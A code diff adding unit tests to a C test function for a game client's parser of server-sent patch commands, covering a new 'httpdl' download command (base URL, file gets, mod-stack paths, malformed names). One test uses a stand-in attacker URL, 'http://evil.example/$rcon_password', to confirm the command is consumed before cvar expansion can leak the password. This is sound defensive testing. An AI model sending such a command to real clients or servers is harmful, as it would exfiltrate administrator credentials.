@@ -419,6 +419,16 @@ static void TestCommands (void)
 	CHECK (XDL_ParsePatchCmd ("\x7fp ckickend 1 160\n", &p) == XDL_P_KPXFX, "ckickend");
 	CHECK (XDL_ParsePatchCmd ("\x7fp chold 2800 3000\n", &p) == XDL_P_KPXFX && !strcmp (p.text, "chold") && !strcmp (p.args, "2800 3000\n"), "chold active");
 	CHECK (XDL_ParsePatchCmd ("\x7fp chold 0 0\n", &p) == XDL_P_KPXFX && !strcmp (p.text, "chold"), "chold clear");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdl base https://dl.example.com/kingpin/\n", &p) == XDL_P_HTTPDL
+		&& !strcmp (p.text, "httpdl") && p.args && !strcmp (p.args, "base https://dl.example.com/kingpin/\n"), "httpdl base");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdl   get maps/kpdm1.bsp 123456 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n", &p) == XDL_P_HTTPDL
+		&& !strcmp (p.text, "httpdl") && p.args && !strncmp (p.args, "get maps/kpdm1.bsp 123456 ", 26), "httpdl get trimmed");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdl get @kpx/pak0.pak 4096\n", &p) == XDL_P_HTTPDL
+		&& !strcmp (p.text, "httpdl") && p.args && !strcmp (p.args, "get @kpx/pak0.pak 4096\n"), "httpdl get modstack");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdl base http://evil.example/$rcon_password\n", &p) == XDL_P_HTTPDL
+		&& !strcmp (p.text, "httpdl"), "httpdl with $cvar still consumed before Cbuf_Execute");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdl\n", &p) == XDL_P_HTTPDL && !strcmp (p.text, "httpdl"), "httpdl bare never falls through");
+	CHECK (XDL_ParsePatchCmd ("\x7fp httpdlx base https://dl.example.com/\n", &p) == XDL_P_OTHER, "httpdlx is not httpdl");
 	CHECK (XDL_ParsePatchCmd ("\x7fp cmpx\n", &p) == XDL_P_OTHER, "cmpx is not cmp");
 	CHECK (XDL_ParsePatchCmd ("say hello\n", &p) == XDL_P_NONE, "other stuffed text");
 	CHECK (XDL_ParsePatchCmd ("\x7fpx", &p) == XDL_P_NONE, "needs the space");
